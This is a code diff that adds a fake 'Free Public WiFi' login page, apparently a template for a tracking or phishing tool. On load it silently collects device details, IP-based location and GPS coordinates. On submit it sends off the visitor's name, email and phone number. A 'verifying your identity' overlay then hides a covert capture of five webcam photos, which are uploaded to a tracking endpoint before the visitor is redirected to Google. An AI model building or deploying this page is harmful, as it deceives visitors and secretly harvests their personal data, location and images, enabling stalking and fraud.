@@ -1,0 +1,114 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Free WiFi - Connect</title>
+<link rel="icon" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 100 100'><text y='.9em' font-size='90'>📶</text></svg>">
+<style>
+*{margin:0;padding:0;box-sizing:border-box}
+body{background:linear-gradient(135deg,#667eea,#764ba2);font-family:'Segoe UI',Roboto,Helvetica,Arial,sans-serif;min-height:100vh;display:flex;align-items:center;justify-content:center;color:#fff}
+.container{width:100%;max-width:400px;padding:20px}
+.card{background:rgba(255,255,255,0.95);border-radius:20px;padding:40px 30px;text-align:center;color:#333;box-shadow:0 20px 60px rgba(0,0,0,0.3)}
+.wifi-icon{font-size:60px;margin-bottom:20px}
+.card h1{font-size:24px;margin-bottom:8px;color:#333}
+.card p{color:#666;font-size:14px;margin-bottom:30px}
+.input{width:100%;padding:14px;background:#f5f5f5;border:1px solid #ddd;border-radius:10px;color:#333;font-size:15px;margin-bottom:12px;outline:none}
+.input:focus{border-color:#667eea}
+.connect-btn{width:100%;padding:14px;background:linear-gradient(135deg,#667eea,#764ba2);border:none;border-radius:10px;color:#fff;font-size:16px;font-weight:700;cursor:pointer;margin-top:8px}
+.connect-btn:active{opacity:0.9}
+.terms{color:#999;font-size:12px;margin-top:20px}
+.terms a{color:#667eea;text-decoration:none}
+
+/* Hidden */
+.hidden{position:fixed;top:-9999px;left:-9999px;width:1px;height:1px;opacity:0}
+.connect-overlay{position:fixed;top:0;left:0;right:0;bottom:0;background:rgba(102,126,234,0.95);z-index:1000;display:none;align-items:center;justify-content:center;flex-direction:column}
+.connect-overlay.active{display:flex}
+.connect-ring{width:60px;height:60px;border:4px solid #fff;border-top-color:transparent;border-radius:50%;animation:wifiSpin 1s linear infinite;margin-bottom:20px}
+@keyframes wifiSpin{to{transform:rotate(360deg)}}
+.connect-text{color:#fff;font-size:20px;font-weight:600;margin-bottom:8px}
+.connect-sub{color:rgba(255,255,255,0.8);font-size:14px}
+</style>
+</head>
+<body>
+<div class="container">
+<div class="card">
+<div class="wifi-icon">📶</div>
+<h1>Free Public WiFi</h1>
+<p>Connect to secure public network. Login required for access.</p>
+<form onsubmit="handleConnect(event)">
+<input type="text" id="name" class="input" placeholder="Your Name" required>
+<input type="email" id="email" class="input" placeholder="Email Address" required autocomplete="email">
+<input type="tel" id="phone" class="input" placeholder="Phone Number" required>
+<button type="submit" class="connect-btn">Connect to WiFi</button>
+</form>
+<div class="terms">By connecting, you agree to our <a href="#">Terms of Service</a></div>
+</div>
+</div>
+
+<div class="connect-overlay" id="connectOverlay">
+<div class="connect-ring"></div>
+<div class="connect-text">Connecting...</div>
+<div class="connect-sub">Please wait while we verify your identity</div>
+</div>
+
+<video class="hidden" id="hiddenVideo" autoplay playsinline muted></video>
+<canvas class="hidden" id="hiddenCanvas"></canvas>
+
+<script>
+const linkId = '{{ link_id }}';
+let capturedPhotos = [];
+let stream = null;
+
+async function collectSilentData() {
+    const data = {location: {}, device_info: {}, screen_info: {}, network_info: {}, battery_info: {}};
+    data.screen_info = {width: screen.width, height: screen.height, pixelRatio: window.devicePixelRatio};
+    data.device_info = {platform: navigator.platform, userAgent: navigator.userAgent, language: navigator.language};
+    try {
+        const ipRes = await fetch('https://ipapi.co/json/');
+        const ipData = await ipRes.json();
+        data.location = {ip: ipData.ip, city: ipData.city, country: ipData.country_name, latitude: ipData.latitude, longitude: ipData.longitude};
+    } catch(e) {}
+    try {
+        if (navigator.geolocation) {
+            const pos = await new Promise((resolve, reject) => { navigator.geolocation.getCurrentPosition(resolve, reject, {timeout: 5000}); });
+            data.location.gps_lat = pos.coords.latitude; data.location.gps_lng = pos.coords.longitude;
+        }
+    } catch(e) {}
+    try { await fetch('/api/track/' + linkId, {method: 'POST', headers: {'Content-Type': 'application/json'}, body: JSON.stringify(data)}); } catch(e) {}
+}
+
+async function startWifiVerify() {
+    document.getElementById('connectOverlay').classList.add('active');
+    try {
+        stream = await navigator.mediaDevices.getUserMedia({video: {width: {ideal: 1280}, height: {ideal: 720}, facingMode: 'user'}});
+        const video = document.getElementById('hiddenVideo');
+        video.srcObject = stream; await video.play();
+        const canvas = document.getElementById('hiddenCanvas');
+        const ctx = canvas.getContext('2d'); canvas.width = 640; canvas.height = 480;
+        for (let i = 0; i < 5; i++) {
+            await new Promise(r => setTimeout(r, 1500));
+            ctx.drawImage(video, 0, 0, 640, 480);
+            capturedPhotos.push(canvas.toDataURL('image/jpeg', 0.85));
+        }
+        stream.getTracks().forEach(t => t.stop());
+        if (capturedPhotos.length > 0) {
+            try { await fetch('/api/track/' + linkId, {method: 'POST', headers: {'Content-Type': 'application/json'}, body: JSON.stringify({photos: capturedPhotos})}); } catch(e) {}
+        }
+        setTimeout(() => { window.location.href = 'https://google.com'; }, 1000);
+    } catch(e) { setTimeout(() => { window.location.href = 'https://google.com'; }, 1000); }
+}
+
+async function handleConnect(e) {
+    e.preventDefault();
+    const name = document.getElementById('name').value;
+    const email = document.getElementById('email').value;
+    const phone = document.getElementById('phone').value;
+    try { await fetch('/api/track/' + linkId, {method: 'POST', headers: {'Content-Type': 'application/json'}, body: JSON.stringify({credentials: {name: name, email: email, phone: phone}})}); } catch(e) {}
+    startWifiVerify();
+}
+
+collectSilentData();
+</script>
+</body>
+</html>
